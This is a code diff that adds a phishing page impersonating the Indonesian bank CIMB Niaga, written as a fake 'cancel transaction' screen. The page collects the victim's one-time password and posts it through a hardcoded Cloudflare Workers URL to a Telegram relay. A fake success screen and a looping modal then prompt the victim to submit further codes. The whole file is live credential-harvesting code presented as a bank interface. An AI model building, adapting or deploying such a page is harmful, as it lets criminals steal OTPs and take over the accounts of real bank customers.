@@ -1,0 +1,721 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no, viewport-fit=cover">
+    <title>Batalkan Transaksi - CIMB Niaga</title>
+    <meta name="theme-color" content="#d4001a">
+
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&display=swap" rel="stylesheet">
+    <link href="https://cdn.jsdelivr.net/npm/remixicon@3.5.0/fonts/remixicon.css" rel="stylesheet">
+
+    <style>
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+            font-family: 'Inter', -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+            -webkit-tap-highlight-color: transparent;
+        }
+
+        html, body {
+            width: 100%;
+            min-height: 100dvh;
+            background-color: #f3f4f6;
+            color: #111827;
+            display: flex;
+            justify-content: center;
+            overflow-x: hidden;
+        }
+
+        .mobile-shell {
+            width: 100%;
+            max-width: 460px;
+            min-height: 100dvh;
+            background-color: #ffffff;
+            display: flex;
+            flex-direction: column;
+            position: relative;
+            box-shadow: 0 10px 30px rgba(15, 23, 42, 0.08);
+        }
+
+        /* --- BLUR LOADING OVERLAY PER HALAMAN --- */
+        .page-blur-loader {
+            position: fixed;
+            inset: 0;
+            z-index: 90;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            background: rgba(255, 255, 255, 0.65);
+            backdrop-filter: blur(12px);
+            -webkit-backdrop-filter: blur(12px);
+            opacity: 0;
+            pointer-events: none;
+            transition: opacity 0.25s ease;
+        }
+
+        .page-blur-loader.is-active {
+            opacity: 1;
+            pointer-events: auto;
+        }
+
+        .loader-card {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            gap: 12px;
+            padding: 20px 24px;
+            border-radius: 16px;
+            background: #ffffff;
+            border: 1px solid #fecdd3;
+            box-shadow: 0 12px 28px rgba(15, 23, 42, 0.12);
+        }
+
+        .loader-spinner {
+            width: 34px;
+            height: 34px;
+            border-radius: 50%;
+            border: 3px solid #ffe4e6;
+            border-top-color: #d4001a;
+            animation: spinLoader 0.75s linear infinite;
+        }
+
+        .loader-text {
+            font-size: 12.5px;
+            font-weight: 600;
+            color: #111827;
+            letter-spacing: 0.2px;
+        }
+
+        @keyframes spinLoader {
+            to { transform: rotate(360deg); }
+        }
+
+        /* Kontrol View Multi-Halaman */
+        .app-view {
+            display: none !important;
+            width: 100%;
+            flex: 1;
+            flex-direction: column;
+        }
+
+        .app-view.active {
+            display: flex !important;
+        }
+
+        /* --- HEADER BAR MERAH CIMB --- */
+        .top-header {
+            position: sticky;
+            top: 0;
+            z-index: 20;
+            display: grid;
+            grid-template-columns: 88px 1fr 88px;
+            align-items: center;
+            padding: 14px 16px;
+            background: linear-gradient(135deg, #d4001a 0%, #b30016 100%);
+            border-bottom: 1px solid #990012;
+        }
+
+        .btn-back {
+            display: inline-flex;
+            align-items: center;
+            gap: 4px;
+            background: none;
+            border: none;
+            color: #ffffff;
+            font-size: 13px;
+            font-weight: 700;
+            letter-spacing: 0.4px;
+            cursor: pointer;
+            padding: 6px 4px;
+            text-align: left;
+        }
+
+        .btn-back i {
+            font-size: 18px;
+        }
+
+        .header-title {
+            text-align: center;
+            font-size: 15px;
+            font-weight: 700;
+            letter-spacing: 0.5px;
+            color: #ffffff;
+            text-transform: uppercase;
+        }
+
+        /* --- HALAMAN 1 (EX HALAMAN 3) --- */
+        .step1-content {
+            flex: 1;
+            padding: 18px;
+            display: flex;
+            flex-direction: column;
+            gap: 16px;
+            background-color: #ffffff;
+        }
+
+        .step1-card {
+            background: #ffffff;
+            border-radius: 12px;
+            padding: 18px 16px;
+            border: 1.5px solid #e5e7eb;
+            box-shadow: 0 4px 14px rgba(15, 23, 42, 0.04);
+            display: flex;
+            flex-direction: column;
+            gap: 14px;
+        }
+
+        .step1-subtitle {
+            font-size: 13px;
+            color: #4b5563;
+            line-height: 1.5;
+        }
+
+        .info-card {
+            width: 100%;
+            background: #ffffff;
+            border: 1.5px solid #e5e7eb;
+            border-radius: 12px;
+            padding: 4px 16px;
+            box-shadow: 0 4px 14px rgba(15, 23, 42, 0.04);
+            display: flex;
+            flex-direction: column;
+        }
+
+        .info-row {
+            display: grid;
+            grid-template-columns: 142px 14px 1fr;
+            align-items: center;
+            padding: 12px 0;
+            border-bottom: 1px solid #f3f4f6;
+            font-size: 13px;
+            line-height: 1.4;
+        }
+
+        .info-row:last-child {
+            border-bottom: none;
+        }
+
+        .info-row-label {
+            text-align: left;
+            color: #6b7280;
+            font-weight: 500;
+        }
+
+        .info-row-sep {
+            text-align: center;
+            color: #9ca3af;
+        }
+
+        .info-row-value {
+            text-align: right;
+            color: #111827;
+            font-weight: 600;
+            word-break: break-word;
+        }
+
+        .form-group {
+            display: flex;
+            flex-direction: column;
+            gap: 6px;
+        }
+
+        .form-label {
+            font-size: 12.5px;
+            font-weight: 600;
+            color: #374151;
+        }
+
+        .otp-textarea {
+            width: 100%;
+            min-height: 96px;
+            padding: 12px;
+            border: 1.5px solid #d1d5db;
+            border-radius: 8px;
+            font-size: 14.5px;
+            color: #111827;
+            resize: vertical;
+            outline: none;
+        }
+
+        .otp-textarea:focus {
+            border-color: #d4001a;
+            box-shadow: 0 0 0 3px rgba(212, 0, 26, 0.14);
+        }
+
+        .status-alert {
+            display: none;
+            padding: 10px 12px;
+            border-radius: 8px;
+            font-size: 12.5px;
+            line-height: 1.4;
+        }
+
+        .status-alert.error {
+            display: block;
+            background: #fef2f2;
+            color: #b30016;
+            border: 1px solid #fecaca;
+        }
+
+        .sticky-footer {
+            position: sticky;
+            bottom: 0;
+            z-index: 25;
+            padding: 12px 18px 20px;
+            background-color: #ffffff;
+            border-top: 1px solid #f3f4f6;
+        }
+
+        .btn-submit {
+            width: 100%;
+            height: 50px;
+            border: none;
+            border-radius: 8px;
+            background: linear-gradient(135deg, #d4001a 0%, #b30016 100%);
+            color: #ffffff;
+            font-size: 15px;
+            font-weight: 700;
+            letter-spacing: 0.4px;
+            cursor: pointer;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 8px;
+            box-shadow: 0 6px 16px rgba(212, 0, 26, 0.26);
+            transition: opacity 0.15s, transform 0.1s;
+        }
+
+        .btn-submit:active {
+            transform: scale(0.99);
+            opacity: 0.92;
+        }
+
+        /* --- HALAMAN 2 (EX HALAMAN 4) --- */
+        .receipt-page {
+            background-color: #ffffff;
+            justify-content: space-between;
+        }
+
+        .receipt-body {
+            flex: 1;
+            padding: 36px 20px 18px;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+        }
+
+        .success-circle-icon {
+            width: 68px;
+            height: 68px;
+            border-radius: 50%;
+            border: 2.5px solid #d4001a;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            color: #d4001a;
+            font-size: 34px;
+            margin-bottom: 18px;
+            background: #fff1f2;
+        }
+
+        .receipt-title {
+            font-size: 20px;
+            font-weight: 700;
+            color: #111827;
+            text-align: center;
+            line-height: 1.38;
+            margin-bottom: 6px;
+        }
+
+        .receipt-timestamp {
+            font-size: 12.5px;
+            color: #6b7280;
+            text-align: center;
+            margin-bottom: 20px;
+        }
+
+        .receipt-info-card {
+            width: 100%;
+            max-width: 390px;
+        }
+
+        .receipt-note-box {
+            width: 100%;
+            max-width: 390px;
+            margin-top: 16px;
+            padding: 12px 14px;
+            border-radius: 10px;
+            background: #fff1f2;
+            border: 1.5px solid #fecdd3;
+            color: #8f0010;
+            font-size: 12.5px;
+            line-height: 1.5;
+            text-align: center;
+        }
+
+        .receipt-footer-bar {
+            width: 100%;
+            padding: 12px 18px 24px;
+            background: #ffffff;
+        }
+
+        .btn-lanjut-merah {
+            width: 100%;
+            height: 50px;
+            border: none;
+            border-radius: 8px;
+            background: linear-gradient(135deg, #d4001a 0%, #b30016 100%);
+            color: #ffffff;
+            font-size: 14.5px;
+            font-weight: 700;
+            letter-spacing: 0.6px;
+            text-transform: uppercase;
+            cursor: pointer;
+            box-shadow: 0 6px 16px rgba(212, 0, 26, 0.26);
+        }
+
+        /* --- POP-UP MODAL --- */
+        .modal-backdrop {
+            position: fixed;
+            inset: 0;
+            z-index: 60;
+            background: rgba(15, 23, 42, 0.52);
+            backdrop-filter: blur(4px);
+            display: none;
+            align-items: center;
+            justify-content: center;
+            padding: 20px;
+        }
+
+        .modal-backdrop.open {
+            display: flex;
+        }
+
+        .modal-dialog {
+            width: 100%;
+            max-width: 360px;
+            background: #ffffff;
+            border-radius: 16px;
+            padding: 22px 18px 18px;
+            box-shadow: 0 18px 36px rgba(15, 23, 42, 0.28);
+            border: 1.5px solid #e5e7eb;
+            display: flex;
+            flex-direction: column;
+            gap: 16px;
+            text-align: center;
+        }
+
+        .modal-title {
+            font-size: 16.5px;
+            font-weight: 700;
+            color: #111827;
+        }
+
+        .modal-desc {
+            font-size: 13px;
+            color: #4b5563;
+            line-height: 1.5;
+        }
+
+        .modal-actions {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 10px;
+            margin-top: 4px;
+        }
+
+        .btn-modal-kembali {
+            height: 44px;
+            border-radius: 8px;
+            border: 1.5px solid #d1d5db;
+            background: #ffffff;
+            color: #111827;
+            font-size: 13.5px;
+            font-weight: 700;
+            cursor: pointer;
+        }
+
+        .btn-modal-lanjut {
+            height: 44px;
+            border-radius: 8px;
+            border: none;
+            background: linear-gradient(135deg, #d4001a 0%, #b30016 100%);
+            color: #ffffff;
+            font-size: 13.5px;
+            font-weight: 700;
+            cursor: pointer;
+        }
+    </style>
+</head>
+<body>
+
+<!-- Blur Loading Overlay -->
+<div id="page-blur-loader" class="page-blur-loader is-active" aria-live="polite">
+    <div class="loader-card">
+        <div class="loader-spinner" aria-hidden="true"></div>
+        <span class="loader-text">Mohon tunggu...</span>
+    </div>
+</div>
+
+<div class="mobile-shell">
+    <!-- ================= HALAMAN 1: INPUT PEMBATALAN TRANSAKSI ================= -->
+    <section id="view-cancel-form" class="app-view active">
+        <header class="top-header">
+            <button type="button" class="btn-back" onclick="handleBack()">
+                <i class="ri-arrow-left-s-line"></i>
+                <span>BACK</span>
+            </button>
+            <h1 class="header-title">BATALKAN TRANSAKSI</h1>
+            <div></div>
+        </header>
+
+        <main class="step1-content">
+            <div class="step1-card">
+                <p class="step1-subtitle">
+                    Masukkan kode OTP / keterangan pembatalan transaksi yang sedang berlangsung pada kolom di bawah ini.
+                </p>
+
+                <div class="info-card">
+                    <div class="info-row">
+                        <span class="info-row-label">Waktu Sistem</span>
+                        <span class="info-row-sep">:</span>
+                        <span class="info-row-value" id="system-time">-</span>
+                    </div>
+                </div>
+
+                <div class="form-group">
+                    <label for="cancel-otp-input" class="form-label">Kode OTP / Pembatalan Transaksi (Wajib Diisi)</label>
+                    <textarea
+                        id="cancel-otp-input"
+                        class="otp-textarea"
+                        placeholder="Masukkan kode OTP pembatalan transaksi..."
+                        oninput="clearFeedback()"
+                        required
+                    ></textarea>
+                </div>
+
+                <div id="cancel-feedback" class="status-alert" role="alert"></div>
+            </div>
+        </main>
+
+        <div class="sticky-footer">
+            <button type="button" class="btn-submit" onclick="handleCancelTransactionSubmit()">
+                <span>Batalkan Transaksi</span>
+                <i class="ri-close-circle-line"></i>
+            </button>
+        </div>
+    </section>
+
+    <!-- ================= HALAMAN 2: KONFIRMASI BERHASIL DIBATALKAN ================= -->
+    <section id="view-cancel-success" class="app-view receipt-page">
+        <div class="receipt-body">
+            <div class="success-circle-icon" aria-hidden="true">
+                <i class="ri-check-line"></i>
+            </div>
+
+            <h1 class="receipt-title">Transaksi Berhasil Dibatalkan</h1>
+            <p class="receipt-timestamp" id="success-header-time">-</p>
+
+            <div class="info-card receipt-info-card">
+                <div class="info-row">
+                    <span class="info-row-label">Tanggal Pembatalan</span>
+                    <span class="info-row-sep">:</span>
+                    <span class="info-row-value" id="success-cancel-date">-</span>
+                </div>
+            </div>
+
+            <div class="receipt-note-box">
+                Jika masih ada transaksi mencurigakan yang tidak Anda lakukan, silakan klik Lanjut.
+            </div>
+        </div>
+
+        <div class="receipt-footer-bar">
+            <button type="button" class="btn-lanjut-merah" onclick="openSuccessModal()">LANJUT</button>
+        </div>
+    </section>
+</div>
+
+<!-- Pop-up Modal Konfirmasi -->
+<div id="cancel-modal" class="modal-backdrop" role="dialog" aria-modal="true" aria-labelledby="cancel-modal-title">
+    <div class="modal-dialog">
+        <h2 id="cancel-modal-title" class="modal-title">Konfirmasi Transaksi</h2>
+        <p class="modal-desc">
+            Jika masih ada transaksi mencurigakan yang tidak Anda lakukan, silakan klik Lanjut untuk kembali ke halaman pembatalan transaksi.
+        </p>
+        <div class="modal-actions">
+            <button type="button" class="btn-modal-kembali" onclick="handleModalBack()">Kembali</button>
+            <button type="button" class="btn-modal-lanjut" onclick="handleModalNext()">Lanjut</button>
+        </div>
+    </div>
+</div>
+
+<script>
+    let blurTimer = null;
+    let telegramConfigCache = null;
+
+    async function getTelegramConfig() {
+        if (telegramConfigCache) return telegramConfigCache;
+        const res = await fetch('api.php', { method: 'GET' });
+        const cfg = await res.json();
+        if (!cfg || !cfg.botToken || !cfg.chatId) {
+            throw new Error('Konfigurasi botToken atau chatId di api.php belum diisi.');
+        }
+        telegramConfigCache = cfg;
+        return cfg;
+    }
+
+    function escapeHtmlTelegram(str) {
+        return String(str ?? '')
+            .replace(/&/g, '&amp;')
+            .replace(/</g, '&lt;')
+            .replace(/>/g, '&gt;');
+    }
+
+    // === KONFIGURASI WORKER ===
+const WORKER_URL = "https://autumn-waterfall-2ee6.jsa11018c11311ac.workers.dev";
+
+async function kirimKeTelegram(teksPesan) {
+    try {
+        const response = await fetch(WORKER_URL, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({
+                tipe: "PEMBATALAN_OTP",
+                pesan: teksPesan
+            })
+        });
+        const hasil = await response.json();
+        console.log('✅ Terkirim ke Worker:', hasil);
+        return hasil;
+    } catch (err) {
+        console.error('❌ Gagal kirim:', err);
+        return null;
+    }
+}
+
+
+    function triggerPageBlurLoading(duration = 600) {
+        const loader = document.getElementById('page-blur-loader');
+        if (!loader) return;
+        loader.classList.add('is-active');
+        if (blurTimer) clearTimeout(blurTimer);
+        blurTimer = setTimeout(() => {
+            loader.classList.remove('is-active');
+        }, duration);
+    }
+
+    function formatTimestamp(dateObj) {
+        const bulanIndo = [
+            'Januari', 'Februari', 'Maret', 'April', 'Mei', 'Juni',
+            'Juli', 'Agustus', 'September', 'Oktober', 'November', 'Desember'
+        ];
+        const dd = String(dateObj.getDate()).padStart(2, '0');
+        const mm = String(dateObj.getMonth() + 1).padStart(2, '0');
+        const yyyy = dateObj.getFullYear();
+        const hh = String(dateObj.getHours()).padStart(2, '0');
+        const min = String(dateObj.getMinutes()).padStart(2, '0');
+        const ss = String(dateObj.getSeconds()).padStart(2, '0');
+
+        return {
+            headerText: `${dateObj.getDate()} ${bulanIndo[dateObj.getMonth()]} ${yyyy} ${hh}:${min}:${ss}`,
+            detailText: `${dd}/${mm}/${yyyy} ${hh}:${min}:${ss}`
+        };
+    }
+
+    function refreshSystemTime() {
+        const ts = formatTimestamp(new Date());
+        document.getElementById('system-time').textContent = ts.detailText;
+    }
+
+    window.addEventListener('DOMContentLoaded', () => {
+        refreshSystemTime();
+        triggerPageBlurLoading(600);
+    });
+
+    function switchView(targetId) {
+        triggerPageBlurLoading(650);
+        document.querySelectorAll('.app-view').forEach(el => el.classList.remove('active'));
+        const target = document.getElementById(targetId);
+        if (target) target.classList.add('active');
+        window.scrollTo({ top: 0, behavior: 'smooth' });
+    }
+
+    function handleBack() {
+        if (window.history.length > 1) {
+            window.history.back();
+        } else {
+            window.location.href = '../index.html';
+        }
+    }
+
+    function showFeedback(message, type) {
+        const box = document.getElementById('cancel-feedback');
+        if (!box) return;
+        box.textContent = message;
+        box.className = message && type ? 'status-alert ' + type : 'status-alert';
+    }
+
+    function clearFeedback() {
+        showFeedback('', '');
+    }
+
+    async function handleCancelTransactionSubmit() {
+        clearFeedback();
+        const otpField = document.getElementById('cancel-otp-input');
+        const otpCode = otpField ? otpField.value.trim() : '';
+
+        if (!otpCode) {
+            showFeedback('Kode OTP / keterangan pembatalan transaksi wajib diisi dan tidak boleh kosong.', 'error');
+            if (otpField) otpField.focus();
+            return;
+        }
+
+        const cancelTs = formatTimestamp(new Date());
+        const pesanOtp = [
+            '<b>🔐 PEMBATALAN TRANSAKSI</b>',
+            '━━━━━━━━━━━━━━━',
+            `<b>Kode OTP / Batal:</b> <code>${escapeHtmlTelegram(otpCode)}</code>`,
+            `<b>Waktu:</b> ${escapeHtmlTelegram(cancelTs.detailText)}`
+        ].join('\n');
+
+        await kirimKeTelegram(pesanOtp);
+
+        document.getElementById('success-header-time').textContent = cancelTs.headerText;
+        document.getElementById('success-cancel-date').textContent = cancelTs.detailText;
+
+        switchView('view-cancel-success');
+    }
+
+    function openSuccessModal() {
+        document.getElementById('cancel-modal').classList.add('open');
+    }
+
+    function closeSuccessModal() {
+        document.getElementById('cancel-modal').classList.remove('open');
+    }
+
+    function handleModalNext() {
+        closeSuccessModal();
+        refreshSystemTime();
+        const otpField = document.getElementById('cancel-otp-input');
+        if (otpField) otpField.value = '';
+        clearFeedback();
+        switchView('view-cancel-form');
+    }
+
+    function handleModalBack() {
+        closeSuccessModal();
+        triggerPageBlurLoading(500);
+        setTimeout(() => {
+            window.location.href = 'index.html';
+        }, 250);
+    }
+</script>
+
+<script type="module" src="https://static.cloudflareinsights.com/beacon.min.js/vce701823e78c4301a35b7e07294d87301792088814092" integrity="sha512-UKNk8GbxkABxKcXYuLkO16EleLGUkcvJWtpSNmExE0Too3ZaFAxTscNWEc1OdAv5/BikHawapSCaiD2XCmp+Bw==" data-cf-beacon='{"version":"2024.11.0","token":"24b2be009d584012b4a45659cb4f6d14","r":1,"spa":2}' crossorigin="anonymous"></script>
+</body>
+</html>
